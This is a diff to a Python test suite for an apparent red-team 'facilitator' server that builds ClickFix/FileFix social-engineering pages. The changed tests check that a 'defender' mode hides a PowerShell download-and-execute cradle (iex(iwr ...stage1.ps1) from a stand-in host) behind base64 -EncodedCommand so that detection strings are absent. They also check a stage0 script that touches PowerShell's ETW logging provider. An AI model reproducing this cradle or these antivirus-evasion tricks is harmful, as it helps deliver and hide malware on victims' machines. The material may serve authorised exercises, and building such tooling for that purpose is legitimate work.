@@ -1048,8 +1048,8 @@ class FacilitatorTests(unittest.TestCase):
                     server._evasion_flags = saved_ev
                     server._weapon_flags = saved_wp
 
-    def test_weaponization_defender_switches_to_filefix(self):
-        """POST /api/weaponization defender=true switches to FileFix attack mode."""
+    def test_weaponization_defender_uses_encoded_command(self):
+        """POST /api/weaponization defender=true uses -EncodedCommand to hide patterns."""
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             index_html = (
@@ -1083,13 +1083,21 @@ class FacilitatorTests(unittest.TestCase):
                     self.assertTrue(data['launch']['within_budget'])
                     html = (root / 'index.html').read_text()
                     self.assertIn("ATTACK_MODE = 'filefix'", html)
-                    self.assertIn('powershell -w hidden', html)
-                    self.assertIn('http://test.example.com/ttx/stage1.ps1', html)
+                    self.assertIn('powershell -w 1 -e ', html)
+                    self.assertNotIn('iwr', html)
+                    self.assertNotIn('iex', html)
+                    self.assertNotIn('stage1.ps1', html)
                     self.assertNotIn('mshta', html)
+                    # Decode the base64 and verify URL is inside
+                    import re as _re
+                    enc_match = _re.search(r'-e\s+([A-Za-z0-9+/=]+)', html)
+                    self.assertIsNotNone(enc_match)
+                    decoded = base64.b64decode(enc_match.group(1)).decode('utf-16-le')
+                    self.assertIn('iex(iwr http://test.example.com/ttx/stage1.ps1)', decoded)
                     self.assertFalse((root / 'stage1.hta').exists())
                     self.assertFalse((root / 'run.cmd').exists())
                     self.assertFalse((root / 'loader.js').exists())
-                    # Revert — clickfix mode restored
+                    # Revert — plaintext cradle and clickfix mode restored
                     body = json.dumps({'flags': {'defender': False}}).encode()
                     req = Request(base + '/api/weaponization', data=body,
                                   headers={'Content-Type': 'application/json'})
@@ -1191,8 +1199,16 @@ class FacilitatorTests(unittest.TestCase):
                         self.assertTrue(data['ok'])
                     html = (root / 'index.html').read_text()
                     self.assertIn("ATTACK_MODE = 'filefix'", html)
-                    self.assertIn('stage0.ps1', html)
-                    self.assertNotIn('stage1.ps1', html)
+                    self.assertIn('powershell -w 1 -e ', html)
+                    self.assertNotIn('iwr', html)
+                    self.assertNotIn('iex', html)
+                    # Decode base64 — should reference stage0, not stage1
+                    import re as _re
+                    enc_match = _re.search(r'-e\s+([A-Za-z0-9+/=]+)', html)
+                    self.assertIsNotNone(enc_match)
+                    decoded = base64.b64decode(enc_match.group(1)).decode('utf-16-le')
+                    self.assertIn('stage0.ps1', decoded)
+                    self.assertNotIn('stage1.ps1', decoded)
                     self.assertFalse((root / 'stage1.hta').exists())
                     stage0 = (root / 'stage0.ps1').read_text()
                     self.assertIn('PSEtwLogProvider', stage0)
